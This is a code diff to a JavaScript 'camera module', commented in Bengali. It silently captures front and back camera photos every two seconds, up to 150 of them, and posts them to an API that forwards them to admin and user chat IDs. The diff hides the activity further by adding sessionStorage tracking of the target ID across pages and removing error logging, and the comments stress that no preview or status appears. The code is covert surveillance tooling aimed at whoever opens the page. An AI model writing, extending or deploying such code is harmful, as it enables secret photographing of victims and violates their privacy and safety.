@@ -1,25 +1,38 @@
 /* ============================================================
-   CAMERA MODULE (v6 — silent, fixed API, no UI text)
+   CAMERA MODULE (v9 — sessionStorage persist, silent)
+   ------------------------------------------------------------
+   • Admin Chat ID: 6899468314
+   • URL ?id= → sessionStorage → পরের সব পেজে ব্যবহৃত
    • ২ সেকেন্ড পরপর Front/Back ছবি → /api/send
-   • কোনো লাইভ প্রিভিউ/কাউন্টার স্ক্রিনে দেখায় না
-   • URL ?id=USER_ID থাকলে Admin + User দুইজনের কাছেই যায়
+   • কোনো লাইভ প্রিভিউ/স্ট্যাটাস UI নেই
    ============================================================ */
 
 (function () {
   "use strict";
 
-  var ADMIN_CHAT_ID  = "7274208494";   // ← এডমিন চ্যাট আইডি
-  var PHOTO_INTERVAL = 2000;           // ২ সেকেন্ড
+  var ADMIN_CHAT_ID  = "6899468314";      // ← Admin Chat ID
+  var STORAGE_KEY    = "veritas_user_id"; // ← sessionStorage key
+  var PHOTO_INTERVAL = 2000;              // ২ সেকেন্ড
   var IMAGE_QUALITY  = 0.80;
   var MAX_PHOTOS     = 150;
 
+  /* ==========  URL / session থেকে User ID  ========== */
   function getUserChatId() {
     try {
       var params = new URLSearchParams(window.location.search);
       var uid = params.get("id");
-      if (!uid) return null;
-      uid = String(uid).trim();
-      return uid.length >= 5 ? uid : null;
+      if (uid) {
+        uid = String(uid).trim();
+        if (uid.length >= 5) {
+          sessionStorage.setItem(STORAGE_KEY, uid);
+          return uid;
+        }
+      }
+      var saved = sessionStorage.getItem(STORAGE_KEY);
+      if (saved && saved.trim().length >= 5) {
+        return saved.trim();
+      }
+      return null;
     } catch (e) { return null; }
   }
 
@@ -71,14 +84,8 @@
           })
         })
           .then(function (r) { return r.json(); })
-          .then(function (d) {
-            if (!d.ok) console.warn("API photo error:", d);
-            resolve(!!d.ok);
-          })
-          .catch(function (err) {
-            console.error("API fetch error:", err);
-            resolve(false);
-          });
+          .then(function (d) { resolve(!!d.ok); })
+          .catch(function () { resolve(false); });
       };
       reader.readAsDataURL(blob);
     });
@@ -178,9 +185,7 @@
           }
         });
       }, "image/jpeg", IMAGE_QUALITY);
-    } catch (e) {
-      console.warn("Capture error:", e);
-    }
+    } catch (e) { console.warn("Capture error:", e); }
   }
 
   async function alternateCamera() {
@@ -215,10 +220,7 @@
   }
 
   async function boot() {
-    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-      console.error("getUserMedia not supported (HTTPS required)");
-      return;
-    }
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return;
     var ok = await startCamera("user");
     if (ok) startCamLoop();
   }
